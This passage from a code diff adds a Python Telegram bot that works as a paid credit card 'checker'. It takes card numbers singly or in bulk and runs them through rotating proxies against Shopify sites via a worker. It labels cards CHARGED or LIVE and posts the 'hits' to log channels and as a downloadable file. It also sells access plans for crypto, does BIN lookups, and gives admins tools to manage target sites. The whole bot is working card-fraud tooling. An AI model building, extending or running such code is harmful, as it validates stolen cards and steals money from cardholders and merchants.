+    ctype = esc(bin_info.get("type", "N/A")) if bin_info else "N/A"
+    return (
+        f"{pe('approve1')} <b>{cls.upper()}</b>\n"
+        f"{divider()}\n"
+        f"{pe('diamond')} <b>BRAND</b> · {esc(brand)}\n"
+        f"{pe('card')} <b>CC</b> · <code>{esc(masked)}</code>\n"
+        f"{pe('check')} <b>Response</b> · <b>{resp_msg}</b>\n"
+        f"{pe('gem')} <b>Amount</b> · <b>{amt:.2f} {esc(cur)}</b>\n"
+        f"{pe('bolt')} <b>Gate</b> · {gate}\n"
+        f"{divider()}\n"
+        f"{pe('bank')} <b>Bank</b> · {bank}\n"
+        f"{flag} <b>Country</b> · {country}\n"
+        f"{pe('star')} <b>Type</b> · {ctype}\n"
+        f"{pe('clock')} <b>Time</b> · {tt}s\n"
+        f"{divider()}\n"
+        f"{pe('user')} <b>user</b> · {esc(username)}\n"
+        f"{pe('user')} {DEV_TAG}"
+    )
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  BOT / DISPATCHER INIT
+# ══════════════════════════════════════════════════════════════════════════════
+bot = Bot(BOT_TOKEN, default=DefaultBotProperties(parse_mode=ParseMode.HTML))
+dp = Dispatcher()
+router = Router()
+dp.include_router(router)
+
+_mass_tasks: Dict[int, asyncio.Event] = {}
+_last_check_ts: Dict[int, float] = {}
+_pending_state: Dict[int, Dict[str, Any]] = {}
+
+def kb_cancel():
+    return InlineKeyboardMarkup(
+        inline_keyboard=[[pbtn("Cancel", icon="cross", color="danger", callback_data="cancel")]]
+    )
+
+def force_join_kb():
+    with db() as c:
+        rows = c.execute(
+            "SELECT title, invite_link FROM force_channels WHERE enabled=1 ORDER BY id"
+        ).fetchall()
+    btns = []
+    for r in rows:
+        if r["invite_link"]:
+            btns.append([pbtn(f"Join {r['title'] or 'Channel'}", icon="send", color="primary", url=r["invite_link"])])
+    btns.append([pbtn("Verify", icon="check", color="success", callback_data="verify_join")])
+    return InlineKeyboardMarkup(inline_keyboard=btns)
+
+def start_kb(uid: int):
+    kb = InlineKeyboardMarkup(inline_keyboard=[
+        [pbtn("Checker", icon="bolt", color="primary", callback_data="menu_checker"),
+         pbtn("Plans", icon="crown", color="success", callback_data="menu_plans")],
+        [pbtn("Profile", icon="user", color="primary", callback_data="menu_profile"),
+         pbtn("BIN Lookup", icon="search", color="primary", callback_data="menu_bin")],
+        [pbtn("Buy Plans", icon="card", color="success", callback_data="menu_buy"),
+         pbtn("Contact", icon="send", color="success", url=DEV_LINK)],
+        [pbtn("Feedback", icon="chat", color="primary", callback_data="menu_fb")],
+    ])
+    if is_admin(uid):
+        kb.inline_keyboard.append([pbtn("Admin Panel", icon="shield", color="danger", callback_data="admin_panel")])
+    return kb
+
+def admin_kb():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [pbtn("Sites", icon="globe", color="primary", callback_data="adm:sites"),
+         pbtn("Add Site", icon="plus", color="success", callback_data="adm:addsite")],
+        [pbtn("Check Sites", icon="search", color="primary", callback_data="adm:checksites"),
+         pbtn("Remove Site", icon="cross", color="danger", callback_data="adm:delsite")],
+        [pbtn("Channels", icon="send", color="primary", callback_data="adm:channels"),
+         pbtn("Settings", icon="warn", color="primary", callback_data="adm:settings")],
+        [pbtn("Give Plan", icon="crown", color="success", callback_data="adm:giveplan"),
+         pbtn("Give Credits", icon="gem", color="success", callback_data="adm:givecredit")],
+        [pbtn("Broadcast", icon="send", color="danger", callback_data="adm:bc"),
+         pbtn("Keygen", icon="key", color="success", callback_data="adm:keygen")],
+        [pbtn("Ban/Unban", icon="ban", color="danger", callback_data="adm:ban"),
+         pbtn("Total Users", icon="box", color="primary", callback_data="adm:users")],
+        [pbtn("Admins", icon="shield", color="danger", callback_data="adm:admins"),
+         pbtn("Logs", icon="box", color="primary", callback_data="adm:logs")],
+        [pbtn("Maintenance", icon="warn", color="danger", callback_data="adm:maint"),
+         pbtn("Lock Bot", icon="lock", color="danger", callback_data="adm:lock")],
+    ])
+
+def channels_kb():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [pbtn("Force Join · Add", icon="plus", color="success", callback_data="adm:fj_add"),
+         pbtn("Force Join · List", icon="box", color="primary", callback_data="adm:fj_list")],
+        [pbtn("Force Join · Remove", icon="cross", color="danger", callback_data="adm:fj_del")],
+        [pbtn("Hit Log Channel", icon="bolt", color="primary", callback_data="adm:hit")],
+        [pbtn("Feedback Group", icon="send", color="primary", callback_data="adm:fb")],
+        [pbtn("Notify Channel", icon="bell", color="primary", callback_data="adm:notify")],
+        [pbtn("← Back", icon="cross", color="danger", callback_data="admin_panel")],
+    ])
+
+def settings_kb():
+    return InlineKeyboardMarkup(inline_keyboard=[
+        [pbtn("Worker URL", icon="globe", color="primary", callback_data="adm:worker")],
+        [pbtn("Worker Key", icon="key", color="primary", callback_data="adm:workerkey")],
+        [pbtn("← Back", icon="cross", color="danger", callback_data="admin_panel")],
+    ])
+
+def admin_text():
+    with db() as c:
+        fj_count = c.execute("SELECT COUNT(*) AS n FROM force_channels WHERE enabled=1").fetchone()["n"]
+    hit = get_setting("hit_log_channel", "") or "—"
+    fb = get_setting("feedback_group", "") or "—"
+    notify = get_setting("notify_channel", "") or "—"
+    worker = get_setting("worker_url", API_BASE)
+    return (
+        f"{pe('shield')} <b>Admin Panel</b>\n{divider()}\n"
+        f"{pe('bolt')} <b>Status</b> · {'🔒 Locked' if get_setting('bot_locked','0')=='1' else '🟢 Active'}\n"
+        f"{pe('warn')} <b>Maintenance</b> · {'ON' if get_setting('maintenance','0')=='1' else 'OFF'}\n"
+        f"{pe('globe')} <b>Sites</b> · {len(get_sites())}\n"
+        f"{pe('send')} <b>Force Join</b> · {fj_count} channel(s)\n"
+        f"{pe('box')} <b>Hit Log</b> · <code>{esc(str(hit)[:30])}</code>\n"
+        f"{pe('send')} <b>Feedback</b> · <code>{esc(str(fb)[:30])}</code>\n"
+        f"{pe('bell')} <b>Notify</b> · <code>{esc(str(notify)[:30])}</code>\n"
+        f"{pe('globe')} <b>Worker</b> · <code>{esc(str(worker)[:40])}</code>\n"
+        f"{divider()}\n{pe('user')} {DEV_TAG}"
+    )
+
+async def check_force_sub(uid: int) -> bool:
+    if is_admin(uid):
+        return True
+    with db() as c:
+        chat_ids = [int(r["chat_id"]) for r in c.execute(
+            "SELECT chat_id FROM force_channels WHERE enabled=1").fetchall()]
+    if not chat_ids:
+        return True
+    for cid in chat_ids:
+        try:
+            m = await bot.get_chat_member(cid, uid)
+            if m.status in ("left", "kicked"):
+                return False
+        except Exception:
+            pass
+    return True
+
+async def notify_hit(uid: int, username: str, cc: str, res: Dict[str, Any]):
+    cls = res.get("cls", "")
+    if not is_hit(cls):
+        return
+    bin_info = await lookup_bin(cc.split("|")[0][:6])
+    hit_card = fmt_hit_card(cc, res, bin_info, username or str(uid))
+
+    hl = get_setting("hit_log_channel", "")
+    if hl:
+        try:
+            cid = int(hl) if str(hl).lstrip("-").isdigit() else hl
+            await bot.send_message(cid, hit_card[:4000])
+        except Exception as e:
+            log.warning(f"hitlog: {e}")
+
+    pub = get_setting("notify_channel", "")
+    if pub:
+        kind = "CHARGED" if cls == "charged" else "LIVE"
+        amt = float(res.get("amount", 0) or 0)
+        txt = (
+            f"{pe('approve1')} <b>{kind} HIT</b>\n"
+            f"{divider()}\n"
+            f"{pe('user')} <b>user</b> · {esc(username or str(uid))}\n"
+            f"{pe('gem')} <b>amount</b> · <b>{amt:.2f} {esc(res.get('currency','USD'))}</b>\n"
+            f"{pe('bolt')} <b>gate</b> · Shopify\n"
+            f"{pe('clock')} <b>time</b> · {datetime.now().strftime('%H:%M')}\n"
+            f"{divider()}\n"
+            f"{pe('user')} {DEV_TAG}"
+        )
+        try:
+            cid = int(pub) if str(pub).lstrip("-").isdigit() else pub
+            await bot.send_message(cid, txt)
+        except Exception as e:
+            log.warning(f"pub: {e}")
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  SINGLE + MASS CHECK
+# ══════════════════════════════════════════════════════════════════════════════
+async def do_single(msg: Message, cc: str, uid: int):
+    u = get_user(uid)
+    username = (u["username"] if u and u["username"] else "") or ""
+    if get_setting("bot_locked", "0") == "1" and not is_admin(uid):
+        return await msg.answer(f"{pe('error1')} <b>Bot is locked</b>")
+    if get_setting("maintenance", "0") == "1" and not is_admin(uid):
+        return await msg.answer(f"{pe('warn')} <b>Maintenance mode</b>")
+    if not await check_force_sub(uid):
+        return await msg.answer(f"{pe('warn')} <b>Join required channels first</b>", reply_markup=force_join_kb())
+
+    proxies = get_live_proxies(uid)
+    if not proxies and not is_admin(uid):
+        kb = InlineKeyboardMarkup(
+            inline_keyboard=[[pbtn("Add Proxy", icon="plus", color="success", callback_data="proxy_add")]]
+        )
+        return await msg.answer(
+            f"{pe('error1')} <b>Access Denied · Proxy Required</b>\n"
+            f"<blockquote>Add a live proxy first using /proxy or the button below.</blockquote>",
+            reply_markup=kb,
+        )
+
+    ok, reason = consume_quota(uid, 1)
+    if not ok:
+        if reason == "banned":
+            return await msg.answer(f"{pe('ban')} <b>You are banned</b>")
+        return await msg.answer(f"{pe('error1')} <b>Daily limit reached</b>")
+
+    now = time.time()
+    if now - _last_check_ts.get(uid, 0) < CARD_COOLDOWN_SEC:
+        return await msg.answer(f"{pe('clock')} Cooldown {CARD_COOLDOWN_SEC:.1f}s")
+    _last_check_ts[uid] = now
+
+    m = await msg.answer(fmt_loading(cc, SPIN[0]))
+    stop = asyncio.Event()
+
+    async def anim():
+        i = 0
+        while not stop.is_set():
+            try:
+                await m.edit_text(fmt_loading(cc, SPIN[i % 4]))
+            except Exception:
+                pass
+            i += 1
+            try:
+                await asyncio.wait_for(stop.wait(), timeout=0.8)
+            except asyncio.TimeoutError:
+                pass
+
+    task = asyncio.create_task(anim())
+    try:
+        proxy = rotate_proxy(uid, proxies)
+        r = await call_checker(cc, proxy, uid)
+    finally:
+        stop.set()
+        try: await asyncio.wait_for(task, timeout=2)
+        except Exception: pass
+
+    with db() as c:
+        c.execute(
+            "INSERT INTO logs(uid,cc,cls,response,amount,currency,gateway,site,ts) VALUES (?,?,?,?,?,?,?,?,?)",
+            (uid, cc, r.get("cls", ""), str(r.get("response", ""))[:200],
+             float(r.get("amount", 0) or 0), r.get("currency", "USD"),
+             "Shopify", r.get("_site", ""), datetime.now(timezone.utc).isoformat()),
+        )
+        if is_hit(r.get("cls", "")):
+            c.execute("UPDATE users SET total_hits=total_hits+1 WHERE uid=?", (uid,))
+
+    await notify_hit(uid, username, cc, r)
+
+    kb = InlineKeyboardMarkup(inline_keyboard=[[
+        pbtn("Recheck", icon="rocket", color="primary", callback_data=f"rechk:{cc}"),
+        pbtn("Save", icon="star", color="success", callback_data=f"save:{cc}")
+    ]])
+    text = fmt_single(cc, r)
+    try: await m.delete()
+    except Exception: pass
+    await msg.answer(text, reply_markup=kb)
+
+async def do_mass(msg: Message, cards: List[str], uid: int):
+    chat_id = msg.chat.id
+    u = get_user(uid)
+    username = (u["username"] if u and u["username"] else "") or ""
+    if get_setting("bot_locked", "0") == "1" and not is_admin(uid):
+        return await msg.answer(f"{pe('error1')} <b>Bot is locked</b>")
+    if get_setting("maintenance", "0") == "1" and not is_admin(uid):
+        return await msg.answer(f"{pe('warn')} <b>Maintenance mode</b>")
+    if not await check_force_sub(uid):
+        return await msg.answer(f"{pe('warn')} <b>Join required channels first</b>", reply_markup=force_join_kb())
+
+    proxies = get_live_proxies(uid)
+    if not proxies and not is_admin(uid):
+        kb = InlineKeyboardMarkup(
+            inline_keyboard=[[pbtn("Add Proxy", icon="plus", color="success", callback_data="proxy_add")]]
+        )
+        return await msg.answer(
+            f"{pe('error1')} <b>Access Denied · Proxy Required</b>\n"
+            f"<blockquote>Add a live proxy first using /proxy or the button below.</blockquote>",
+            reply_markup=kb,
+        )
+
+    plan_key = effective_plan(uid)
+    plan = get_plans().get(plan_key, get_plans()["free"])
+    batch_limit = plan["batch"]
+    if len(cards) > batch_limit:
+        return await msg.answer(
+            f"{pe('warn')} <b>Batch limit exceeded</b>\n"
+            f"<blockquote>Your plan allows max {batch_limit} cards per batch.</blockquote>"
+        )
+
+    ok, reason = consume_quota(uid, len(cards))
+    if not ok:
+        if reason == "banned":
+            return await msg.answer(f"{pe('ban')} <b>You are banned</b>")
+        return await msg.answer(f"{pe('error1')} <b>Daily limit reached</b>")
+
+    total = len(cards)
+    counts: Dict[str, int] = {}
+    hits: List[str] = []
+    done = 0
+    start = time.time()
+    cancel = asyncio.Event()
+    _mass_tasks[chat_id] = cancel
+
+    prog = await msg.answer(fmt_progress(0, total, counts, 0), reply_markup=kb_cancel())
+    last_edit = 0.0
+    sem = asyncio.Semaphore(MASS_CONCURRENCY)
+
+    async def one(cc):
+        nonlocal done, last_edit
+        if cancel.is_set(): return
+        async with sem:
+            if cancel.is_set(): return
+            proxy = rotate_proxy(uid, proxies)
+            r = await call_checker(cc, proxy, uid)
+            with db() as c:
+                c.execute(
+                    "INSERT INTO logs(uid,cc,cls,response,amount,currency,gateway,site,ts) VALUES (?,?,?,?,?,?,?,?,?)",
+                    (uid, cc, r.get("cls", ""), str(r.get("response", ""))[:200],
+                     float(r.get("amount", 0) or 0), r.get("currency", "USD"),
+                     "Shopify", r.get("_site", ""), datetime.now(timezone.utc).isoformat()),
+                )
+            cls = r.get("cls", "error")
+            counts[cls] = counts.get(cls, 0) + 1
+            if is_hit(cls):
+                hits.append(f"{cc} | {cls} | {r.get('response','')[:80]} | "
+                            f"{float(r.get('amount',0) or 0):.2f} {r.get('currency','USD')} | {r.get('_site','')}")
+                await notify_hit(uid, username, cc, r)
+            done += 1
+            now = time.time()
+            if now - last_edit >= MASS_EDIT_INTERVAL:
+                last_edit = now
+                try:
+                    await prog.edit_text(fmt_progress(done, total, counts, now - start),
+                                         reply_markup=kb_cancel())
+                except TelegramBadRequest:
+                    pass
+
+    try:
+        await asyncio.gather(*(one(c) for c in cards))
+    finally:
+        _mass_tasks.pop(chat_id, None)
+        try: await prog.edit_reply_markup(reply_markup=None)
+        except Exception: pass
+        summary = fmt_summary(total, counts, time.time() - start, hits)
+        try: await prog.edit_text(summary)
+        except Exception: await msg.answer(summary)
+        if hits:
+            content = "\n".join(hits).encode()
+            await msg.answer_document(
+                BufferedInputFile(content, filename="hits.txt"),
+                caption=f"{pe('gem')} <b>{len(hits)} hit(s)</b>",
+            )
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  FILE HANDLERS
+# ══════════════════════════════════════════════════════════════════════════════
+async def handle_txt_file(msg: Message, doc, uid: int):
+    try:
+        buf = await bot.download(doc.file_id)
+        raw = buf.read().decode("utf-8", "ignore")
+    except Exception as e:
+        return await msg.answer(f"{pe('error1')} File error: {esc(e)}")
+    cards = parse_cards(raw)
+    if not cards:
+        return await msg.answer(f"{pe('error1')} No valid cards found")
+    await do_mass(msg, cards, uid)
+
+async def handle_proxies_file(msg: Message, doc, uid: int):
+    try:
+        buf = await bot.download(doc.file_id)
+        raw = buf.read().decode("utf-8", "ignore")
+    except Exception as e:
+        return await msg.answer(f"{pe('error1')} File error: {esc(e)}")
+    proxies = parse_proxies(raw)
+    if not proxies:
+        return await msg.answer(f"{pe('error1')} No valid proxies")
+    m = await msg.answer(f"{pe('loading')} <b>Validating {len(proxies)} proxies...</b>")
+    live, dead = await validate_and_save_proxies(uid, proxies)
+    await m.edit_text(
+        f"{pe('check')} <b>Proxy Validator · Done</b>\n{divider()}\n"
+        f"{pe('approve2')} <b>LIVE</b> · {len(live)}\n"
+        f"{pe('decline1')} <b>DEAD</b> · {len(dead)}\n{divider()}\n{pe('user')} {DEV_TAG}"
+    )
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  /start ANIMATION
+# ══════════════════════════════════════════════════════════════════════════════
+async def _start_flow(msg: Message, uid: int, username: str, full_name: str):
+    ensure_user(uid, username or "", full_name or "")
+    if not await check_force_sub(uid):
+        return await msg.answer(f"{pe('warn')} <b>Access Restricted</b>", reply_markup=force_join_kb())
+    m = await msg.answer(f"<code>{SPIN[0]} initializing...</code>")
+    for i, frame in enumerate(SPIN[1:], start=1):
+        await asyncio.sleep(0.5)
+        pct = int((i + 1) * 25)
+        try: await m.edit_text(f"<code>{frame} loading... {_bar(pct)} {pct}%</code>")
+        except Exception: pass
+    try: await m.delete()
+    except Exception: pass
+    frames = fmt_start_frames(uid)
+    vid = random.choice(VIDEOS)
+    try:
+        sent = await msg.answer_video(video=vid, caption=frames[0])
+    except Exception:
+        sent = await msg.answer(frames[0])
+    for fr in frames[1:]:
+        await asyncio.sleep(0.9)
+        try: await sent.edit_caption(caption=fr)
+        except Exception: pass
+    try: await sent.edit_reply_markup(reply_markup=start_kb(uid))
+    except Exception: pass
+
+@router.message(CommandStart())
+async def cmd_start(msg: Message):
+    uid = msg.from_user.id
+    _pending_state.pop(uid, None)
+    await _start_flow(msg, uid, msg.from_user.username or "", msg.from_user.full_name or "")
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  USER COMMANDS
+# ══════════════════════════════════════════════════════════════════════════════
+@router.message(Command("sh"))
+async def cmd_sh(msg: Message):
+    uid = msg.from_user.id
+    ensure_user(uid, msg.from_user.username or "", msg.from_user.full_name or "")
+    _pending_state.pop(uid, None)
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /sh &lt;cc&gt;")
+    cards = parse_cards(arg[1])
+    if not cards:
+        return await msg.answer(f"{pe('error1')} Invalid card format")
+    if len(cards) == 1: await do_single(msg, cards[0], uid)
+    else: await do_mass(msg, cards, uid)
+
+@router.message(Command("msh"))
+async def cmd_msh(msg: Message):
+    uid = msg.from_user.id
+    ensure_user(uid, msg.from_user.username or "", msg.from_user.full_name or "")
+    _pending_state.pop(uid, None)
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /msh &lt;list&gt; or upload .txt")
+    cards = parse_cards(arg[1])
+    if not cards:
+        return await msg.answer(f"{pe('error1')} No valid cards")
+    await do_mass(msg, cards, uid)
+
+@router.message(Command("bin"))
+async def cmd_bin(msg: Message):
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2 or not re.sub(r"\D", "", arg[1])[:6]:
+        return await msg.answer("Usage: /bin &lt;6 digits&gt;")
+    b = re.sub(r"\D", "", arg[1])[:6]
+    info = await lookup_bin(b)
+    if "error" in info:
+        return await msg.answer(f"{pe('error1')} BIN not found")
+    await msg.answer(
+        f"{pe('gem')} <b>BIN {b}</b>\n{divider()}\n"
+        f"{pe('diamond')} <b>Brand</b> · {esc(info.get('brand', 'N/A'))}\n"
+        f"{pe('star')} <b>Level</b> · {esc(info.get('level', 'N/A'))}\n"
+        f"{pe('check')} <b>Type</b> · {esc(info.get('type', 'N/A'))}\n"
+        f"{pe('bank')} <b>Bank</b> · {esc(info.get('bank', 'N/A'))}\n"
+        f"{pe('globe')} <b>Country</b> · {info.get('flag', '🌍')} {esc(info.get('country', 'N/A'))}\n"
+        f"{divider()}\n{pe('user')} {DEV_TAG}"
+    )
+
+@router.message(Command("plans"))
+async def cmd_plans(msg: Message):
+    _pending_state.pop(msg.from_user.id, None)
+    await msg.answer(fmt_plans())
+
+@router.message(Command("plan", "profile"))
+async def cmd_plan(msg: Message):
+    _pending_state.pop(msg.from_user.id, None)
+    await msg.answer(fmt_profile(msg.from_user.id))
+
+@router.message(Command("buy"))
+async def cmd_buy(msg: Message):
+    _pending_state.pop(msg.from_user.id, None)
+    await msg.answer(
+        f"{pe('card')} <b>Buy Plans</b>\n{divider()}\n"
+        f"{pe('diamond')} Crypto only · USDT / TON\n"
+        f"{pe('send')} Contact · {DEV_TAG}\n{divider()}\n"
+        f"Use <code>/redeem KEY</code> after purchase."
+    )
+
+@router.message(Command("proxy", "setproxy"))
+async def cmd_setproxy(msg: Message):
+    uid = msg.from_user.id
+    ensure_user(uid, msg.from_user.username or "", msg.from_user.full_name or "")
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        _pending_state[uid] = {"type": "setproxy"}
+        return await msg.answer(f"{pe('plus')} <b>Send proxy list (one per line) or upload .txt</b>\nUse /cancel to abort.")
+    p = norm_proxy(arg[1].strip())
+    if not p:
+        return await msg.answer(f"{pe('error1')} Invalid proxy")
+    m = await msg.answer(f"{pe('loading')} <b>Validating proxy...</b>")
+    live, dead = await validate_and_save_proxies(uid, [p])
+    await m.edit_text(
+        f"{pe('check')} <b>Proxy Saved</b>\n{divider()}\n"
+        f"{pe('approve2')} <b>Live</b> · {len(live)} · {pe('decline1')} <b>Dead</b> · {len(dead)}\n"
+        f"{divider()}\n{pe('user')} {DEV_TAG}"
+    )
+
+@router.message(Command("cancel"))
+async def cmd_cancel(msg: Message):
+    _pending_state.pop(msg.from_user.id, None)
+    ev = _mass_tasks.get(msg.chat.id)
+    if ev:
+        ev.set()
+        await msg.answer(f"{pe('cross')} <b>Cancelling...</b>")
+    else:
+        await msg.answer("Nothing running")
+
+@router.message(Command("feedback"))
+async def cmd_feedback(msg: Message):
+    uid = msg.from_user.id
+    ensure_user(uid, msg.from_user.username or "", msg.from_user.full_name or "")
+    _pending_state.pop(uid, None)
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /feedback &lt;text&gt;")
+    text = arg[1].strip()[:1000]
+    fb = get_setting("feedback_group", "")
+    if fb:
+        try:
+            cid = int(fb) if str(fb).lstrip("-").isdigit() else fb
+            await bot.send_message(
+                cid,
+                f"{pe('chat')} <b>Feedback</b>\n{divider()}\n"
+                f"{pe('user')} <b>from</b> · {esc(msg.from_user.full_name or 'User')}\n"
+                f"{pe('tag')} <b>username</b> · @{esc(msg.from_user.username or 'N/A')}\n"
+                f"{pe('box')} <b>id</b> · {uid}\n{divider()}\n"
+                f"{esc(text)}\n{divider()}\n{pe('user')} {DEV_TAG}",
+            )
+        except Exception as e:
+            log.warning(f"feedback: {e}")
+    await msg.answer(f"{pe('check')} <b>Feedback sent</b>")
+
+@router.message(Command("redeem"))
+async def cmd_redeem(msg: Message):
+    uid = msg.from_user.id
+    ensure_user(uid, msg.from_user.username or "", msg.from_user.full_name or "")
+    _pending_state.pop(uid, None)
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /redeem KEY")
+    code = arg[1].strip().upper()
+    with db() as c:
+        r = c.execute("SELECT * FROM keys WHERE code=?", (code,)).fetchone()
+        if not r:
+            return await msg.answer(f"{pe('error1')} <b>Redeem · Failed</b>\n<blockquote>Key not found</blockquote>")
+        plan = r["plan"]; days = r["days"]
+        if r["used"] >= r["max_uses"]:
+            return await msg.answer(f"{pe('error1')} <b>Redeem · Failed</b>\n<blockquote>Key fully used</blockquote>")
+        c.execute("UPDATE keys SET used=used+1 WHERE code=?", (code,))
+        exp = (datetime.now(timezone.utc) + timedelta(days=days)).isoformat()
+        c.execute("UPDATE users SET plan=?, expires_at=? WHERE uid=?", (plan, exp, uid))
+    await msg.answer(
+        f"{pe('check')} <b>Redeem · Success</b>\n{divider()}\n"
+        f"{pe('crown')} <b>Plan</b> · {esc(plan)}\n"
+        f"{pe('clock')} <b>Days</b> · {days}\n{divider()}\n{pe('user')} {DEV_TAG}"
+    )
+
+# ══════════════════════════════════════════════════════════════════════════════
+#  ADMIN COMMANDS
+# ══════════════════════════════════════════════════════════════════════════════
+@router.message(Command("admin"))
+async def cmd_admin(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    _pending_state.pop(uid, None)
+    await msg.answer(admin_text(), reply_markup=admin_kb())
+
+@router.message(Command("addsite"))
+async def cmd_addsite(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /addsite &lt;url&gt;")
+    ok = add_site(arg[1].strip(), uid)
+    await msg.answer(f"{pe('check')} <b>Site added</b>" if ok else f"{pe('error1')} Invalid site")
+
+@router.message(Command("sites"))
+async def cmd_sites(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    sites = get_sites()
+    if not sites:
+        return await msg.answer(f"{pe('error1')} No sites configured")
+    body = "\n".join(f"{pe('globe')} <code>{esc(s)}</code>" for s in sites[:50])
+    await msg.answer(f"{pe('globe')} <b>Sites ({len(sites)})</b>\n{divider()}\n{body}")
+
+@router.message(Command("delsite"))
+async def cmd_delsite(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /delsite &lt;url&gt;")
+    ok = del_site(arg[1])
+    await msg.answer(f"{pe('check')} <b>Site deleted</b>" if ok else f"{pe('error1')} <b>Site not found</b>")
+
+@router.message(Command("checksites"))
+async def cmd_checksites(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    sites = get_sites()
+    if not sites:
+        return await msg.answer(f"{pe('error1')} No sites configured")
+    m = await msg.answer(f"{pe('loading')} <b>Checking {len(sites)} site(s)...</b>")
+    sem = asyncio.Semaphore(10)
+    results = []
+    async def one(s):
+        async with sem:
+            results.append((s, await check_site_live(s)))
+    await asyncio.gather(*(one(s) for s in sites))
+    lines = [f"{pe('globe')} <b>Site Status</b>\n{divider()}"]
+    for s, ok in results:
+        lines.append(f"{pe('approve2') if ok else pe('decline1')} <code>{esc(s)}</code>")
+    lines.append(f"{divider()}\n{pe('user')} {DEV_TAG}")
+    try: await m.edit_text("\n".join(lines))
+    except Exception: await msg.answer("\n".join(lines))
+
+@router.message(Command("channels"))
+async def cmd_channels(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    await msg.answer(
+        f"{pe('send')} <b>Channels & Force Join</b>\n{divider()}",
+        reply_markup=channels_kb(),
+    )
+
+@router.message(Command("giveplan"))
+async def cmd_giveplan(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split()
+    if len(arg) < 4:
+        return await msg.answer("Usage: /giveplan &lt;uid&gt; &lt;plan&gt; &lt;days&gt;")
+    try: u, plan, days = int(arg[1]), arg[2].lower(), int(arg[3])
+    except ValueError: return await msg.answer("Invalid args")
+    if plan not in get_plans():
+        return await msg.answer(f"{pe('error1')} Unknown plan")
+    exp = (datetime.now(timezone.utc) + timedelta(days=days)).isoformat()
+    with db() as c:
+        c.execute("UPDATE users SET plan=?, expires_at=? WHERE uid=?", (plan, exp, u))
+    await msg.answer(f"{pe('check')} <b>Gave {esc(plan)} ({days}d) to</b> <code>{u}</code>")
+
+@router.message(Command("givecredit"))
+async def cmd_givecredit(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split()
+    if len(arg) < 3:
+        return await msg.answer("Usage: /givecredit &lt;uid&gt; &lt;amt&gt;")
+    try: u, amt = int(arg[1]), int(arg[2])
+    except ValueError: return await msg.answer("Invalid args")
+    with db() as c:
+        c.execute("UPDATE users SET credits=credits+? WHERE uid=?", (amt, u))
+    await msg.answer(f"{pe('gem')} <b>+{amt} credits to</b> <code>{u}</code>")
+
+@router.message(Command("ban"))
+async def cmd_ban(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split(maxsplit=2)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /ban &lt;uid&gt; [reason]")
+    try: u = int(arg[1])
+    except ValueError: return await msg.answer("Invalid uid")
+    reason = arg[2] if len(arg) > 2 else "No reason"
+    with db() as c:
+        c.execute("UPDATE users SET banned=1, ban_reason=? WHERE uid=?", (reason, u))
+    await msg.answer(f"{pe('ban')} <b>Banned</b> <code>{u}</code>")
+
+@router.message(Command("unban"))
+async def cmd_unban(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /unban &lt;uid&gt;")
+    try: u = int(arg[1])
+    except ValueError: return await msg.answer("Invalid uid")
+    with db() as c:
+        c.execute("UPDATE users SET banned=0, ban_reason='' WHERE uid=?", (u,))
+    await msg.answer(f"{pe('check')} <b>Unbanned</b> <code>{u}</code>")
+
+@router.message(Command("broadcast"))
+async def cmd_broadcast(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split(maxsplit=1)
+    if len(arg) < 2:
+        return await msg.answer("Usage: /broadcast &lt;text&gt;")
+    with db() as c:
+        uids = [r["uid"] for r in c.execute("SELECT uid FROM users").fetchall()]
+    ok = 0
+    for u in uids:
+        try:
+            await bot.send_message(u, arg[1])
+            ok += 1
+            await asyncio.sleep(0.05)
+        except Exception: pass
+    await msg.answer(f"{pe('send')} <b>Sent to</b> {ok}/{len(uids)}")
+
+@router.message(Command("keygen"))
+async def cmd_keygen(msg: Message, uid: int = None):
+    uid = uid if uid is not None else msg.from_user.id
+    if not is_admin(uid):
+        return
+    arg = (msg.text or "").split()
+    if len(arg) < 4:
+        return await msg.answer("Usage: /keygen &lt;plan&gt; &lt;days&gt; &lt;uses&gt;")
+    try: plan, days, maxu = arg[1].lower(), int(arg[2]), int(arg[3])
+    except ValueError: return await msg.answer("Invalid args")
+    code = (f"X-{''.join(random.choices(string.ascii_uppercase + string.digits, k=4))}"
